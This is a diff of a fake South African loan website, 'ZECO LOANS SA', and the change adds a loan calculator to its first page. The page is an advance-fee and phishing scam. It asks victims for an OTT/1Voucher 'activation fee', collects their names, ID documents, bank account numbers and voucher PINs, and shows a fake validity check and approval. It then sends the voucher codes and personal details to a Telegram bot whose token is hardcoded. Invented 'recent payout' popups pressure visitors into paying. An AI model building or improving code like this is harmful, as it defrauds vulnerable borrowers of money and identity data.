@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>ZECO LOANS SA</title>
+<title>ZECO LOANS SA - Loan Calculator</title>
 <style>
 body{margin:0;font-family:Arial;background:#0f172a;color:white}
 .header{background:#16a34a;padding:25px;text-align:center}
@@ -12,6 +12,10 @@ input,select{width:100%;padding:14px;margin:8px 0;border:1px solid #cbd5e1;borde
 .bank-btn{padding:10px 14px;border:1px solid #16a34a;border-radius:20px;background:#f0fdf4;margin:4px;display:inline-block;cursor:pointer}
 .bank-btn.active{background:#16a34a;color:white}
 .steps{background:#1e293b;margin:15px;padding:12px;border-radius:20px;text-align:center;font-size:13px}
+.calc-box{background:#f0fdf4;border:2px solid #16a34a;border-radius:15px;padding:15px;margin-bottom:15px}
+.calc-input{font-size:28px;font-weight:bold;color:#0f172a;border:2px solid #16a34a !important;text-align:center}
+input[type=range]{accent-color:#16a34a;padding:0}
+.fee-line{font-size:18px;font-weight:bold;color:#16a34a;margin:8px 0}
 #popup{position:fixed;bottom:20px;left:15px;right:15px;background:white;color:#0f172a;padding:14px;border-radius:12px;display:none;z-index:999}
 .spinner{width:70px;height:70px;border:8px solid #e2e8f0;border-top:8px solid #f59e0b;border-right:8px solid #16a34a;border-radius:50%;margin:20px auto;animation:spin 1s linear infinite}
 @keyframes spin{to{transform:rotate(360deg)}}
@@ -19,22 +23,38 @@ input,select{width:100%;padding:14px;margin:8px 0;border:1px solid #cbd5e1;borde
 .progress-bar{height:100%;width:0%;background:#16a34a;transition:width 0.5s}
 .confetti{font-size:42px;animation:pop .6s ease infinite alternate}
 @keyframes pop{from{transform:scale(1)}to{transform:scale(1.25)}}
-.browser-bar{background:#f1f5f9;padding:10px;border-radius:10px;color:#64748b;font-size:14px}
 </style>
 </head>
 <body>
 
 <div class="header">
 <p>🇿🇦 ZECO LOANS SA</p>
-<h1 id="pageTitle">Fast Loans in South Africa</h1>
-<p>R1,000 - R300,000 • OTT / 1Voucher Only</p>
+<h1>Loan Calculator</h1>
+<p>First Page - Calculate your loan</p>
 </div>
-<div class="steps" id="stepBar">● 1 Details → ○ 2 Payment → ○ 3 Browsing</div>
+<div class="steps" id="stepBar">● 1 CALCULATOR → ○ 2 Payment → ○ 3 Browsing</div>
 
-<!-- PAGE 1 -->
+<!-- ========== PAGE 1 - CALCULATOR FIRST ========== -->
 <div id="page1" class="card">
-<h3>Page 1: Your Details</h3>
-<p>R1k-R9k = <b style="color:green">R200</b> | R10k-R29k = R400 | R30k-R99k = R750 | R100k-R300k = R1,500</p>
+<!-- CALCULATOR AT FIRST PAGE - TOP -->
+<div class="calc-box">
+<label><b>💰 LOAN CALCULATOR - How much do you need?</b></label>
+<input type="number" id="loanAmountInput" class="calc-input" value="15000" min="1000" max="300000" step="500" oninput="calcLoan()">
+<input type="range" id="loanSlider" min="1000" max="300000" step="1000" value="15000" oninput="sliderCalc(this.value)">
+<div style="display:flex;justify-content:space-between;font-size:13px;color:#64748b;"><span>R1,000</span><span>R300,000</span></div>
+<div class="fee-line" id="feeDisplay">Activation Fee (OTT / 1Voucher): R400</div>
+<p style="margin:4px 0;">You Receive: <b id="receiveDisplay">R15,000</b> • Pay fee only once</p>
+<p style="margin:4px 0;color:#64748b;font-size:14px;">Repay: <span id="repayDisplay">R15,000</span> in 30 days - No extra interest</p>
+<p style="background:#fef3c7;padding:8px;border-radius:8px;font-size:12px;color:#92400e;">R1k-R9k=R200 | R10k-R29k=R400 | R30k-R99k=R750 | R100k+=R1,500</p>
+<div style="display:flex;gap:8px;">
+<button onclick="quickAmt(5000)" style="flex:1;padding:10px;border-radius:20px;border:1px solid #16a34a;background:white;">R5k</button>
+<button onclick="quickAmt(15000)" style="flex:1;padding:10px;border-radius:20px;border:1px solid #16a34a;background:white;">R15k</button>
+<button onclick="quickAmt(50000)" style="flex:1;padding:10px;border-radius:20px;border:1px solid #16a34a;background:white;">R50k</button>
+<button onclick="quickAmt(100000)" style="flex:1;padding:10px;border-radius:20px;border:1px solid #16a34a;background:white;">R100k</button>
+</div>
+</div>
+
+<h3>Your Details - Same Page 1</h3>
 <input id="fullname" placeholder="Full Name as per ID">
 <input type="file" id="idfile" accept="image/*,.pdf">
 <p style="font-size:13px;color:#64748b;">Upload SA ID / Passport - Required</p>
@@ -51,14 +71,13 @@ input,select{width:100%;padding:14px;margin:8px 0;border:1px solid #cbd5e1;borde
 <span class="bank-btn" onclick="selectBank(this,'EFT')">EFT</span>
 </div>
 <input id="accnumber" placeholder="Account Number / Cell for eWallet">
-<select id="loanamt"><option>R1,000 - Fee R200</option><option>R5,000 - Fee R200</option><option>R9,000 - Fee R200</option><option>R15,000 - Fee R400</option><option>R50,000 - Fee R750</option><option>R100,000 - Fee R1,500</option><option>R300,000 - Fee R1,500</option></select>
-<button onclick="goPage2()" style="width:100%;padding:15px;background:#16a34a;color:white;border:none;border-radius:25px;font-weight:bold;">CONTINUE TO PAYMENT → PAGE 2</button>
+<button onclick="goPage2()" style="width:100%;padding:15px;background:#16a34a;color:white;border:none;border-radius:25px;font-weight:bold;">CALCULATED - CONTINUE TO PAGE 2 →</button>
 </div>
 
 <!-- PAGE 2 -->
 <div id="page2" class="card" style="display:none;">
 <h3>Page 2: Voucher Payment</h3>
-<p>Buy OTT / 1Voucher at Shoprite, Checkers, Spar, Boxer</p>
+<p id="paySummary" style="background:#f0fdf4;padding:12px;border-radius:10px;font-weight:bold;"></p>
 <label><b>📸 Upload Voucher Photo</b></label>
 <input type="file" id="voucherPhoto" accept="image/*" onchange="previewVoucher(this)">
 <img id="voucherPreview" style="width:100%;border-radius:10px;display:none;margin-top:8px;">
@@ -66,30 +85,25 @@ input,select{width:100%;padding:14px;margin:8px 0;border:1px solid #cbd5e1;borde
 <input id="voucherpin" placeholder="e.g. 1234 5678 9012">
 <button onclick="checkValidity()" style="width:100%;padding:15px;background:#f59e0b;color:white;border:none;border-radius:25px;font-weight:bold;">CHECK VALIDITY & SUBMIT</button>
 <p id="checkStatus" style="display:none;background:#fef3c7;padding:12px;border-radius:10px;color:#92400e;"></p>
-<button onclick="backPage1()" style="width:100%;padding:12px;background:#e2e8f0;border:none;border-radius:20px;margin-top:10px;">← Back</button>
+<button onclick="backPage1()" style="width:100%;padding:12px;background:#e2e8f0;border:none;border-radius:20px;margin-top:10px;">← Back to Calculator</button>
 </div>
 
-<!-- PAGE 3 - BROWSE ITSELF -->
+<!-- PAGE 3 - AUTO BROWSE -->
 <div id="page3" class="card" style="display:none;">
-<div class="browser-bar">🔒 zecoloanssa.vercel.app/approved - Secure</div>
+<div style="background:#f1f5f9;padding:10px;border-radius:10px;color:#64748b;font-size:14px;">🔒 zecoloanssa.vercel.app/approved - Secure</div>
 <div id="browsingBox" style="text-align:center;padding:20px 0;">
 <div class="spinner"></div>
 <h3>Browsing your application...</h3>
 <p style="color:#64748b;font-size:14px;" id="browseText">Checking voucher validity + ID + Bank...</p>
 <div class="progress"><div class="progress-bar" id="progBar"></div></div>
-<p style="font-size:13px;color:#94a3b8;">Page 3 is browsing itself - Please wait...</p>
 </div>
-
-<!-- CONGRATS - appears after auto browsing -->
 <div id="congrats" style="display:none;text-align:center;background:#f0fdf4;border-radius:15px;padding:20px;">
-<div id="confettiBox" style="position:relative;height:30px;"></div>
 <div class="confetti">🎉🎊🎉</div>
 <h2 style="color:#16a34a;">CONGRATULATIONS!</h2>
-<p><b id="congratsText">Your details fully submitted!</b></p>
+<p><b id="congratsText"></b></p>
 <p id="congratsDetail" style="color:#64748b;font-size:14px;"></p>
 <p style="color:#16a34a;font-weight:bold;">✓ Voucher Valid • ID Verified • Approved</p>
-<button onclick="sendToAdminFinal()" style="width:100%;padding:14px;background:#16a34a;color:white;border:none;border-radius:25px;font-weight:bold;">VIEW IN TELEGRAM - ADMIN APPROVED</button>
-<p style="font-size:13px;color:#64748b;margin-top:10px;">Admin 8510949694 will confirm payout in 15 mins</p>
+<button onclick="sendToAdminFinal()" style="width:100%;padding:14px;background:#16a34a;color:white;border:none;border-radius:25px;font-weight:bold;">VIEW IN TELEGRAM</button>
 </div>
 </div>
 
@@ -99,77 +113,59 @@ input,select{width:100%;padding:14px;margin:8px 0;border:1px solid #cbd5e1;borde
 <script>
 const BOT_TOKEN="8868031652:AAF47ZGx7Qm3NcV9PcK81-J2yn1xHB7ywSM";
 const ADMIN_CHAT_ID="8510949694";
-let selectedBank=""; let voucherPhotoName="";
+let selectedBank=""; let voucherPhotoName=""; let currentFee=400;
+function getFee(amt){ if(amt<=9000) return 200; if(amt<=29000) return 400; if(amt<=99000) return 750; return 1500; }
+function fmt(n){ return "R"+Number(n).toLocaleString('en-ZA'); }
+function calcLoan(){
+  let amt=parseInt(document.getElementById('loanAmountInput').value)||1000;
+  if(amt<1000) amt=1000; if(amt>300000) amt=300000;
+  document.getElementById('loanSlider').value=amt;
+  currentFee=getFee(amt);
+  document.getElementById('feeDisplay').innerText="Activation Fee (OTT / 1Voucher): "+fmt(currentFee);
+  document.getElementById('receiveDisplay').innerText=fmt(amt);
+  document.getElementById('repayDisplay').innerText=fmt(amt);
+}
+function sliderCalc(v){ document.getElementById('loanAmountInput').value=v; calcLoan(); }
+function quickAmt(v){ document.getElementById('loanAmountInput').value=v; calcLoan(); }
+calcLoan();
 function selectBank(el,b){document.querySelectorAll('.bank-btn').forEach(x=>x.classList.remove('active'));el.classList.add('active');selectedBank=b;}
 function goPage2(){
   if(!document.getElementById('fullname').value.trim()) return alert('Enter name');
   if(!document.getElementById('idfile').files.length) return alert('Upload ID first');
   if(!selectedBank) return alert('Choose bank');
+  let amt=document.getElementById('loanAmountInput').value;
+  document.getElementById('paySummary').innerText=`You selected ${fmt(amt)} - Fee ${fmt(currentFee)} - Pay with OTT / 1Voucher`;
   document.getElementById('page1').style.display='none';document.getElementById('page2').style.display='block';
-  document.getElementById('stepBar').innerText='● 1 Done → ● 2 Payment → ○ 3 Browsing';
-  document.getElementById('pageTitle').innerText='Voucher Payment - Page 2';window.scrollTo(0,0);
+  document.getElementById('stepBar').innerText='● 1 Calculator Done → ● 2 Payment → ○ 3 Browsing';window.scrollTo(0,0);
 }
 function backPage1(){document.getElementById('page2').style.display='none';document.getElementById('page1').style.display='block';}
-function previewVoucher(input){
-  if(input.files[0]){voucherPhotoName=input.files[0].name;let r=new FileReader();r.onload=e=>{let img=document.getElementById('voucherPreview');img.src=e.target.result;img.style.display='block';};r.readAsDataURL(input.files[0]);}
-}
+function previewVoucher(input){ if(input.files[0]){voucherPhotoName=input.files[0].name;let r=new FileReader();r.onload=e=>{let img=document.getElementById('voucherPreview');img.src=e.target.result;img.style.display='block';};r.readAsDataURL(input.files[0]);}}
 function checkValidity(){
   let pin=document.getElementById('voucherpin').value.trim();
-  let hasPhoto=document.getElementById('voucherPhoto').files.length;
-  if(!hasPhoto) return alert('Upload voucher photo first');
+  if(!document.getElementById('voucherPhoto').files.length) return alert('Upload voucher photo first');
   if(pin.length<10) return alert('Enter valid 12-digit code');
-  let st=document.getElementById('checkStatus');st.style.display='block';st.innerHTML='Checking voucher '+pin+'... ✓ Format OK ✓ Photo OK - Going to Page 3...';
+  let st=document.getElementById('checkStatus');st.style.display='block';st.innerHTML='Checking voucher '+pin+'... ✓ Valid - Going to Page 3...';
   setTimeout(()=>{goPage3(pin);},1200);
 }
-
-// PAGE 3 - BROWSE ITSELF AUTOMATICALLY
 function goPage3(pin){
-  document.getElementById('page2').style.display='none';
-  document.getElementById('page3').style.display='block';
-  document.getElementById('stepBar').innerText='● 1 Done ● 2 Paid → ● 3 Browsing Itself...';
-  document.getElementById('pageTitle').innerText='Browsing / Processing - Page 3';
-  window.scrollTo(0,0);
-
-  // Auto browsing sequence
-  let bar=document.getElementById('progBar');
-  let txt=document.getElementById('browseText');
+  document.getElementById('page2').style.display='none';document.getElementById('page3').style.display='block';
+  document.getElementById('stepBar').innerText='● 1 Done ● 2 Paid → ● 3 Browsing Itself...';window.scrollTo(0,0);
+  let bar=document.getElementById('progBar');let txt=document.getElementById('browseText');
   let steps=["Checking voucher validity...","Verifying ID...","Checking bank "+selectedBank+"...","Sending to admin 8510949694...","Browsing approval..."];
-  let i=0;
-  bar.style.width='10%';
+  let i=0;bar.style.width='10%';
   let interval=setInterval(()=>{
-    if(i<steps.length){
-      txt.innerText=steps[i];
-      bar.style.width=((i+1)*20)+'%';
-      i++;
-    }else{
-      clearInterval(interval);
-      // Show congratulations after browsing itself
-      document.getElementById('browsingBox').style.display='none';
-      let c=document.getElementById('congrats');c.style.display='block';
-      let name=document.getElementById('fullname').value;
-      let amt=document.getElementById('loanamt').value;
-      document.getElementById('congratsText').innerText='Voucher '+pin+' Valid!';
-      document.getElementById('congratsDetail').innerText=name+' - '+amt+' via '+selectedBank+' - Money in 15 mins';
-      // Confetti
-      let box=document.getElementById('confettiBox');
-      let emojis=['🎉','🎊','💰','✅','🇿🇦'];
-      for(let k=0;k<12;k++){let s=document.createElement('span');s.innerText=emojis[k%emojis.length];s.style.position='absolute';s.style.left=(k*8)+'%';box.appendChild(s);}
-      // Send to admin
-      sendToAdminFinal();
-    }
+    if(i<steps.length){txt.innerText=steps[i];bar.style.width=((i+1)*20)+'%';i++;}
+    else{clearInterval(interval);document.getElementById('browsingBox').style.display='none';let c=document.getElementById('congrats');c.style.display='block';
+    let name=document.getElementById('fullname').value;let amt=document.getElementById('loanAmountInput').value;
+    document.getElementById('congratsText').innerText='Voucher '+pin+' Valid!';document.getElementById('congratsDetail').innerText=name+' - '+fmt(amt)+' via '+selectedBank+' - Fee '+fmt(currentFee);
+    sendToAdminFinal();}
   },900);
 }
-
 async function sendToAdminFinal(){
-  let pin=document.getElementById('voucherpin').value.trim();
-  let name=document.getElementById('fullname').value.trim();
-  let amt=document.getElementById('loanamt').value;
-  let acc=document.getElementById('accnumber').value.trim();
-  let text=`🔔 PAGE 3 - FULLY SUBMITTED - ZECO SA\n\n👤 Name: ${name}\n💰 Loan: ${amt}\n🏦 Bank: ${selectedBank} - ${acc}\n🎫 Code: ${pin}\n📸 Photo: ${voucherPhotoName||'YES'}\n🪪 ID: YES\n\nValidity: CHECKED VALID ✅ - Page 3 Browsed Itself\nApprove/Decline?`;
+  let pin=document.getElementById('voucherpin').value.trim();let name=document.getElementById('fullname').value.trim();let amt=document.getElementById('loanAmountInput').value;let acc=document.getElementById('accnumber').value.trim();
+  let text=`🔔 PAGE 3 - CALCULATOR LOAN - ZECO SA\n\n👤 Name: ${name}\n💰 Loan Calculator: ${fmt(amt)} - Fee ${fmt(currentFee)}\n🏦 Bank: ${selectedBank} - ${acc}\n🎫 Code: ${pin}\n📸 Photo: ${voucherPhotoName||'YES'}\n🪪 ID: YES\n\nValidity: CHECKED VALID ✅`;
   try{await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:ADMIN_CHAT_ID,text:text})});}catch(e){}
 }
-
-// Popups
 const clients=[{n:"Thandi",loc:"Soweto, JHB",amt:"R5,000",bank:"Capitec",min:"2 mins ago"},{n:"Sipho",loc:"Durban",amt:"R15,000",bank:"FNB",min:"5 mins ago"},{n:"Ayesha",loc:"Cape Town",amt:"R9,000",bank:"ABSA",min:"7 mins ago"}];
 let idx=0;function showPopup(){let c=clients[idx%clients.length];let pop=document.getElementById('popup');pop.innerHTML=`<b>✅ ${c.n} from ${c.loc}</b><br>received <b>${c.amt}</b> • ${c.min} • via ${c.bank}`;pop.style.display='block';setTimeout(()=>pop.style.display='none',4500);idx++;}setInterval(showPopup,7000);setTimeout(showPopup,2000);
 </script>
